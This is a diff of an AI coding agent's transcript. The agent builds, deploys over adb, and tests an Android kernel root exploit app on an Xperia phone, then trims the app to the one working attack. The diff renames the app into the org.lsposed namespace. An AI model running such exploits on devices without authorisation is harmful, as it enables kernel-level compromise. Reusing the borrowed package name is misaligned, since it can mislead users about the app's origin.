-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_isolated_try1.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_isolated_try1.log`
 >
 > </details>
 >
@@ -5146,7 +5146,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'run-as com.ghostlock.app ls -laZ files | tail -30; run-as com.ghostlock.app ls -l files/ghostlock-v20-20ms-repair files/ksud 2>&1; date +%s'`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege ls -laZ files | tail -30; run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v20-20ms-repair files/ksud 2>&1; date +%s'`
 >
 > </details>
 >
@@ -5156,15 +5156,15 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Explored a file, ran 2 commands</summary>
 >
-> - Ran `adb get-state; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; service check activity; service check package; ps -A | grep -E "ghostlock|ksud" | head -20; run-as com.ghostlock.app sh -c "ls -lZ files/.ghostlock_ksu.log 2>&1; cat files/.ghostlock_ksu.log 2>&1"'`
+> - Ran `adb get-state; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; service check activity; service check package; ps -A | grep -E "lsprivilege|ksud" | head -20; run-as org.lsposed.lsprivilege sh -c "ls -lZ files/.lsprivilege_ksu.log 2>&1; cat files/.lsprivilege_ksu.log 2>&1"'`
 >
-> - Ran `rg -n "ghostlock_ksu|root.sh|pause|sleep|waitpid|child is root|exploit complete|exec" /tmp/ghostlock-main-src | head -100; adb shell 'cat /proc/24623/status 2>&1 | head -30; cat /proc/24623/wchan 2>&1; ps -T -p 24623 -o USER,PID,TID,PPID,STAT,WCHAN,NAME 2>&1'`
+> - Ran `rg -n "lsprivilege_ksu|root.sh|pause|sleep|waitpid|child is root|exploit complete|exec" /tmp/lsprivilege-main-src | head -100; adb shell 'cat /proc/24623/status 2>&1 | head -30; cat /proc/24623/wchan 2>&1; ps -T -p 24623 -o USER,PID,TID,PPID,STAT,WCHAN,NAME 2>&1'`
 >
 > <details><summary>Explored 3 files</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
 >
 > </details>
 >
@@ -5176,12 +5176,12 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > - Ran `set -e
 > cp runlogs/xperia_v20_20ms_repair_isolated_try1.log runlogs/xperia_v20_20ms_repair_isolated_try1.saved.log
-> adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime) boot=$(getprop sys.boot_completed); getenforce; service check activity; service check package; ps -A | grep -E "ghostlock-v20|ksud|ghostlock_root" || true'
+> adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime) boot=$(getprop sys.boot_completed); getenforce; service check activity; service check package; ps -A | grep -E "lsprivilege-v20|ksud|lsprivilege_root" || true'
 > git status --short
 > git log -3 --oneline`
 >
 > - Ran `mkdir -p runlogs
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_isolated_try1.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_isolated_try1.log`
 >
 > <details><summary>Explored a search</summary>
 >
@@ -5189,17 +5189,17 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > </details>
 >
-> - Ran `sed -n '940,1048p' /tmp/ghostlock-main-src/src/core/main.c; git show --stat --oneline 6214132; git diff ea5d617..6214132 -- src/core/main.c`
+> - Ran `sed -n '940,1048p' /tmp/lsprivilege-main-src/src/core/main.c; git show --stat --oneline 6214132; git diff ea5d617..6214132 -- src/core/main.c`
 >
-> - Ran `ls; rg -n "retry_write_stage" . --glob '!ghostlock [2-8]' --glob '!runlogs/**' | head -20; git status --short --branch`
+> - Ran `ls; rg -n "retry_write_stage" . --glob '!lsprivilege [2-8]' --glob '!runlogs/**' | head -20; git status --short --branch`
 >
-> - Ran `rg -n "write_mode|mode == 2|case 2|init_cred" /tmp/ghostlock-main-src/src/core/fops.c /tmp/ghostlock-main-src/src/core/*.c | head -100`
+> - Ran `rg -n "write_mode|mode == 2|case 2|init_cred" /tmp/lsprivilege-main-src/src/core/fops.c /tmp/lsprivilege-main-src/src/core/*.c | head -100`
 >
 > <details><summary>Explored 3 files</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
-> - Read `/tmp/ghostlock-main-src/src/core/fops.c`
-> - Read `/tmp/ghostlock-main-src/src/core/util.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/fops.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/util.c`
 >
 > </details>
 >
@@ -5209,8 +5209,8 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Explored 2 files</summary>
 >
-> - Read `/tmp/ghostlock-fake-ksud`
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-fake-ksud`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
 >
 > </details>
 >
@@ -5232,8 +5232,8 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > - Ran `set -e
 > KSU=/data/app/~~8BvJkpnq-yTS18D6w6tJKA==/me.weishu.kernelsu-QhX6O0vJqBIUVbdlMSXQQw==/lib/arm64/libksud.so
-> adb shell "cat '$KSU' | run-as com.ghostlock.app sh -c 'cat > files/ksud && chmod 700 files/ksud'"
-> adb shell 'run-as com.ghostlock.app ls -l files/ksud'
+> adb shell "cat '$KSU' | run-as org.lsposed.lsprivilege sh -c 'cat > files/ksud && chmod 700 files/ksud'"
+> adb shell 'run-as org.lsposed.lsprivilege ls -l files/ksud'
 > adb reboot
 > for i in $(seq 1 45); do adb get-state >/dev/null 2>&1 && [ "$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r')" = 1 ] && break; sleep 1; done
 > adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime)'`
@@ -5244,7 +5244,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `adb get-state 2>&1; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; service check activity; service check package; ps -A | grep -E "ghostlock-v20|ksud" || true' 2>&1`
+> - Ran `adb get-state 2>&1; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; service check activity; service check package; ps -A | grep -E "lsprivilege-v20|ksud" || true' 2>&1`
 > - Ran `u=$(adb shell cut -d' ' -f1 /proc/uptime 2>/dev/null | tr -d '\r'); printf '<%s>\n' "$u"; awk -v u="$u" 'BEGIN{print u+0; exit !(u>=30)}'; echo rc=$?`
 >
 > </details>
@@ -5254,12 +5254,12 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > <details><summary>Ran 3 commands</summary>
 >
 > - Ran `while :; do u=$(adb shell cut -d' ' -f1 /proc/uptime 2>/dev/null | tr -d '\r'); awk -v u="$u" 'BEGIN{exit !(u>=30)}' && break; sleep 1; done
-> adb shell 'run-as com.ghostlock.app sh -c "cd files && ls -l ksud ghostlock-v20-20ms-repair"'
+> adb shell 'run-as org.lsposed.lsprivilege sh -c "cd files && ls -l ksud lsprivilege-v20-20ms-repair"'
 > mkdir -p runlogs
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_DISABLE_MODULES=1 ./ghostlock-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_real_ksu_try1.log`
-> - Ran `adb shell 'run-as com.ghostlock.app sh -c "cd files && ls -l ksud ghostlock-v20-20ms-repair"'
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_DISABLE_MODULES=1 ./lsprivilege-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_real_ksu_try1.log`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege sh -c "cd files && ls -l ksud lsprivilege-v20-20ms-repair"'
 > mkdir -p runlogs
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_DISABLE_MODULES=1 ./ghostlock-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_real_ksu_try1.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_DISABLE_MODULES=1 ./lsprivilege-v20-20ms-repair 2>&1'" | tee runlogs/xperia_v20_20ms_repair_real_ksu_try1.log`
 > - Ran `adb get-state 2>&1; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cat /proc/uptime); getenforce; service check activity' 2>&1`
 >
 > </details>
@@ -5291,7 +5291,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb get-state && adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cat /proc/uptime); getenforce; service check activity; service check package; run-as com.ghostlock.app ls -l files/ksud files/ghostlock-v20-20ms-repair'`
+> - Ran `adb get-state && adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cat /proc/uptime); getenforce; service check activity; service check package; run-as org.lsposed.lsprivilege ls -l files/ksud files/lsprivilege-v20-20ms-repair'`
 >
 > </details>
 >
@@ -5303,8 +5303,8 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `adb get-state; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; service check activity; service check package; su -c id 2>&1; su 0 id 2>&1; grep -i kernelsu /proc/modules 2>&1 | head; ps -A | grep -E "ksud|ghostlock-v20" || true'`
-> - Ran `sed -n '1,220p' repro/xperia-first-success/README.md | tail -80; cat /tmp/ghostlock-current-log; git status --short`
+> - Ran `adb get-state; adb shell 'echo boot=$(getprop sys.boot_completed) uptime=$(cut -d" " -f1 /proc/uptime); getenforce; service check activity; service check package; su -c id 2>&1; su 0 id 2>&1; grep -i kernelsu /proc/modules 2>&1 | head; ps -A | grep -E "ksud|lsprivilege-v20" || true'`
+> - Ran `sed -n '1,220p' repro/xperia-first-success/README.md | tail -80; cat /tmp/lsprivilege-current-log; git status --short`
 >
 > </details>
 >
@@ -5314,7 +5314,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > - Wrote `./repro/xperia-first-success/README.md` (+8 -0)
 > - Ran `set -e
-> cp "$(cat /tmp/ghostlock-current-log)" repro/xperia-first-success/v20-real-ksu-success.log
+> cp "$(cat /tmp/lsprivilege-current-log)" repro/xperia-first-success/v20-real-ksu-success.log
 > git add repro/xperia-first-success/README.md repro/xperia-first-success/v20-real-ksu-success.log
 > git commit -m 'Document Xperia V20 KernelSU success'
 > git status --short
@@ -5322,8 +5322,8 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > - Ran `mkdir -p runlogs
 > stamp=$(date +%Y%m%d-%H%M%S)
 > log="runlogs/xperia_v20_real_ksu_${stamp}.log"
-> echo "$log" > /tmp/ghostlock-current-log
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 GHOSTLOCK_DISABLE_MODULES=1 ./ghostlock-v20-20ms-repair 2>&1'" | tee "$log"`
+> echo "$log" > /tmp/lsprivilege-current-log
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 LSPRIVILEGE_DISABLE_MODULES=1 ./lsprivilege-v20-20ms-repair 2>&1'" | tee "$log"`
 >
 > </details>
 </details>
@@ -5350,9 +5350,9 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > <details><summary>Explored 5 files, a search</summary>
 >
 > - Searched for `AGENTS.md` in `.`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
 > - Read `./src/core/main.c`
 > - Read `./src/core/offsets_json.c`
 >
@@ -5362,42 +5362,42 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Explored 10 files, a search</summary>
 >
-> - Read `./app/src/main/kotlin/com/ghostlock/app/domain/repository/GhostlockRepository.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/domain/usecase/GhostlockUseCases.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/MainActivity.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
-> - Searched for `xperia|A301SO|5\.15\.189|ghostlock_v2|ghostlock_v3|libghostlock` in `Makefile`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/repository/LSPrivilegeRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/LSPrivilegeUseCases.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
+> - Searched for `xperia|A301SO|5\.15\.189|lsprivilege_v2|lsprivilege_v3|liblsprivilege` in `Makefile`
 > - Read `./Makefile`
 > - Read `./app/build.gradle.kts`
 >
 > </details>
 >
-> - Ran `sed -n '1,240p' app/build.gradle.kts; sed -n '1,180p' .gitignore; find repro -maxdepth 3 -type f | sort; find . -maxdepth 1 -type f -name 'ghostlock *' -print -exec file {} \;`
+> - Ran `sed -n '1,240p' app/build.gradle.kts; sed -n '1,180p' .gitignore; find repro -maxdepth 3 -type f | sort; find . -maxdepth 1 -type f -name 'lsprivilege *' -print -exec file {} \;`
 >
 > <details><summary>Explored 5 files, 3 searches</summary>
 >
-> - Read `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt`
 > - Searched for `action_run` in `res`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/domain/model/KernelSnapshot.kt`
-> - Searched for `KernelSnapshot\(` in `AndroidGhostlockRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/model/KernelSnapshot.kt`
+> - Searched for `KernelSnapshot\(` in `AndroidLSPrivilegeRepository.kt`
 > - Read `./build.gradle.kts`
 > - Read `./src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557/offsets.h`
 > - Read `./src/kernels/offsets.h`
-> - Searched for `TARGET_CONFIG|prepareGhostlockJniLibs|libghostlock_v` in `build.gradle.kts`
+> - Searched for `TARGET_CONFIG|prepareLSPrivilegeJniLibs|liblsprivilege_v` in `build.gradle.kts`
 >
 > </details>
 >
-> - Ran `git log --oneline --decorate -15; git ls-files repro/xperia-first-success | sed -n '1,240p'; git ls-files src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557 app/src/main/kotlin/com/ghostlock/app | sort`
+> - Ran `git log --oneline --decorate -15; git ls-files repro/xperia-first-success | sed -n '1,240p'; git ls-files src/kernels/5.15.189-android13-8-00016-g51bba4309aac-ab14546557 app/src/main/kotlin/org/lsposed/lsprivilege | sort`
 >
 > <details><summary>Explored 5 files</summary>
 >
-> - Read `./app/src/main/kotlin/com/ghostlock/app/domain/model/GhostlockModels.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
-> - Read `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/model/LSPrivilegeModels.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
+> - Read `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt`
 > - Read `./app/src/main/res/values/strings.xml`
 > - Read `./app/src/main/res/values-zh/strings.xml`
 >
@@ -5415,17 +5415,17 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > - Ran `set -e
 > git apply repro/xperia-first-success/v20-20ms-repair.patch
-> git rm app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so app/src/main/jniLibs/arm64-v8a/libghostlock_v3.so
-> cleanup_dir=$(mktemp -d /tmp/ghostlock-pr-cleanup.XXXXXX)
-> mv 'ghostlock 2' 'ghostlock 3' 'ghostlock 4' 'ghostlock 5' 'ghostlock 6' 'ghostlock 7' 'ghostlock 8' repro/xperia-first-success/ghostlock-v16-slide-probe runlogs "$cleanup_dir/"
+> git rm app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so app/src/main/jniLibs/arm64-v8a/liblsprivilege_v3.so
+> cleanup_dir=$(mktemp -d /tmp/lsprivilege-pr-cleanup.XXXXXX)
+> mv 'lsprivilege 2' 'lsprivilege 3' 'lsprivilege 4' 'lsprivilege 5' 'lsprivilege 6' 'lsprivilege 7' 'lsprivilege 8' repro/xperia-first-success/lsprivilege-v16-slide-probe runlogs "$cleanup_dir/"
 > git status --short`
 >
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt` (+0 -6)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/domain/repository/GhostlockRepository.kt` (+0 -4)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/domain/usecase/GhostlockUseCases.kt` (+2 -6)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt` (+2 -40)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockViewModel.kt` (+4 -8)
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/MainActivity.kt` (+0 -2)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt` (+0 -6)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/repository/LSPrivilegeRepository.kt` (+0 -4)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/domain/usecase/LSPrivilegeUseCases.kt` (+2 -6)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt` (+2 -40)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeViewModel.kt` (+4 -8)
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt` (+0 -2)
 > - Wrote `./app/src/main/res/values-zh/strings.xml` (+1 -4)
 > - Wrote `./app/src/main/res/values/strings.xml` (+1 -4)
 >
@@ -5510,13 +5510,13 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > <details><summary>Ran a command</summary>
 >
 > - Ran `set -e
-> cleanup_dir=$(mktemp -d /tmp/ghostlock-build-cleanup.XXXXXX)
+> cleanup_dir=$(mktemp -d /tmp/lsprivilege-build-cleanup.XXXXXX)
 > mv app/build "$cleanup_dir/app-build"
 > ./gradlew :app:assembleDebug`
 >
 > </details>
 >
-> 构建已成功，APK 只会打包主 `libghostlock.so` 和解析器。接着我会移除 PR 中不适合长期维护的逐版本 ELF、补丁和设备日志；用一份简短的 Xperia 支持说明替代。
+> 构建已成功，APK 只会打包主 `liblsprivilege.so` 和解析器。接着我会移除 PR 中不适合长期维护的逐版本 ELF、补丁和设备日志；用一份简短的 Xperia 支持说明替代。
 >
 > <details><summary>Created a file, edited 2 files, explored 2 files, ran 5 commands</summary>
 >
@@ -5536,9 +5536,9 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > - Wrote `./README.md` (+1 -0)
 > - Wrote `./README_ZH.md` (+1 -0)
 >
-> - Ran `rg -n "onRunV|runExploitV|action_run_(base|v2|v3)|libghostlock_v" app src build.gradle.kts README.md README_ZH.md --glob '!build/**' || true; git diff --check; git status --short`
+> - Ran `rg -n "onRunV|runExploitV|action_run_(base|v2|v3)|liblsprivilege_v" app src build.gradle.kts README.md README_ZH.md --glob '!build/**' || true; git diff --check; git status --short`
 >
-> - Ran `./gradlew :app:assembleDebug && unzip -l app/build/outputs/apk/debug/*.apk | rg 'lib/arm64-v8a/(libghostlock|libextract|.*v[23]).*\.so|classes.dex' && rg -n "5\.15\.189-android13-8-00016-g51bba4309aac-ab14546557" app/build/generated/source/supportedKernels/com/ghostlock/app/domain/model/SupportedKernels.kt && strings ghostlock | rg 'attack chain: (Xperia|general)'`
+> - Ran `./gradlew :app:assembleDebug && unzip -l app/build/outputs/apk/debug/*.apk | rg 'lib/arm64-v8a/(liblsprivilege|libextract|.*v[23]).*\.so|classes.dex' && rg -n "5\.15\.189-android13-8-00016-g51bba4309aac-ab14546557" app/build/generated/source/supportedKernels/org/lsposed/lsprivilege/domain/model/SupportedKernels.kt && strings lsprivilege | rg 'attack chain: (Xperia|general)'`
 >
 > - Ran `git branch -a; git ls-files tools/patch_xperia_fast_root.py; git log --oneline --all --decorate -5; git merge-base HEAD origin/main 2>/dev/null || true; git diff --stat origin/main...HEAD 2>/dev/null | tail -80`
 >
@@ -5581,7 +5581,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 验证通过：
 
 - `./gradlew :app:assembleDebug`
-- APK 只包含 `libghostlock.so` 与 `libextract.so`
+- APK 只包含 `liblsprivilege.so` 与 `libextract.so`
 - 已确认二进制包含两条动态选择日志。
 
 > 部署
@@ -5597,9 +5597,9 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 > test -n "$apk"
 > adb get-state
 > adb install -r "$apk"
-> adb shell 'pm path com.ghostlock.app; dumpsys package com.ghostlock.app | grep -m1 versionName; getprop sys.boot_completed; getprop ro.product.model; uname -r'
-> adb shell 'run-as com.ghostlock.app ls -l files/ksud 2>/dev/null || true'`
-> - Ran `adb shell 'am force-stop com.ghostlock.app; monkey -p com.ghostlock.app 1 >/dev/null; sleep 1; dumpsys activity activities | grep -m1 com.ghostlock.app; pidof com.ghostlock.app || true'`
+> adb shell 'pm path org.lsposed.lsprivilege; dumpsys package org.lsposed.lsprivilege | grep -m1 versionName; getprop sys.boot_completed; getprop ro.product.model; uname -r'
+> adb shell 'run-as org.lsposed.lsprivilege ls -l files/ksud 2>/dev/null || true'`
+> - Ran `adb shell 'am force-stop org.lsposed.lsprivilege; monkey -p org.lsposed.lsprivilege 1 >/dev/null; sleep 1; dumpsys activity activities | grep -m1 org.lsposed.lsprivilege; pidof org.lsposed.lsprivilege || true'`
 >
 > </details>
 </details>
@@ -5639,7 +5639,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 </details>
 
 > 新测试失败了，回滚到刚才成功的版本，把执行成功的攻击的按钮以外的其他版本删掉，但是先不整理架构
-> [@README.md](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/README.md)
+> [@README.md](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/README.md)
 
 <details><summary>1 previous message</summary>
 
@@ -5649,7 +5649,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 </details>
 
 > 新测试失败了，回滚到刚才成功的版本，把执行成功的攻击的按钮以外的其他版本删掉，但是先不整理架构
-> [@README.md](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/README.md)
+> [@README.md](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/README.md)
 
 <details><summary>12 previous messages</summary>
 
@@ -5657,7 +5657,7 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `git status --short --branch && git revert --no-edit 8922d51 && git status --short && shasum -a 256 repro/xperia-first-success/ghostlock-v20-20ms-repair app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so app/src/main/jniLibs/arm64-v8a/libghostlock_v3.so app/src/main/jniLibs/arm64-v8a/libghostlock.so 2>/dev/null || true`
+> - Ran `git status --short --branch && git revert --no-edit 8922d51 && git status --short && shasum -a 256 repro/xperia-first-success/lsprivilege-v20-20ms-repair app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so app/src/main/jniLibs/arm64-v8a/liblsprivilege_v3.so app/src/main/jniLibs/arm64-v8a/liblsprivilege.so 2>/dev/null || true`
 >
 > </details>
 >
@@ -5665,12 +5665,12 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Edited 3 files, ran 2 commands</summary>
 >
-> - Ran `cp repro/xperia-first-success/ghostlock-v20-20ms-repair app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so
-> shasum -a 256 app/src/main/jniLibs/arm64-v8a/libghostlock_v2.so`
-> - Wrote `./app/src/main/kotlin/com/ghostlock/app/ui/GhostlockUi.kt` (+0 -36)
+> - Ran `cp repro/xperia-first-success/lsprivilege-v20-20ms-repair app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so
+> shasum -a 256 app/src/main/jniLibs/arm64-v8a/liblsprivilege_v2.so`
+> - Wrote `./app/src/main/kotlin/org/lsposed/lsprivilege/ui/LSPrivilegeUi.kt` (+0 -36)
 > - Wrote `./app/src/main/res/values-zh/strings.xml` (+1 -1)
 > - Wrote `./app/src/main/res/values/strings.xml` (+1 -1)
-> - Ran `./gradlew :app:assembleDebug && apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1) && unzip -p "$apk" lib/arm64-v8a/libghostlock_v2.so | shasum -a 256 && unzip -l "$apk" | rg 'lib/arm64-v8a/libghostlock(_v[23])?\.so' && git diff --check && git status --short`
+> - Ran `./gradlew :app:assembleDebug && apk=$(find app/build/outputs/apk/debug -maxdepth 1 -name '*.apk' -type f | head -1) && unzip -p "$apk" lib/arm64-v8a/liblsprivilege_v2.so | shasum -a 256 && unzip -l "$apk" | rg 'lib/arm64-v8a/liblsprivilege(_v[23])?\.so' && git diff --check && git status --short`
 >
 > </details>
 >
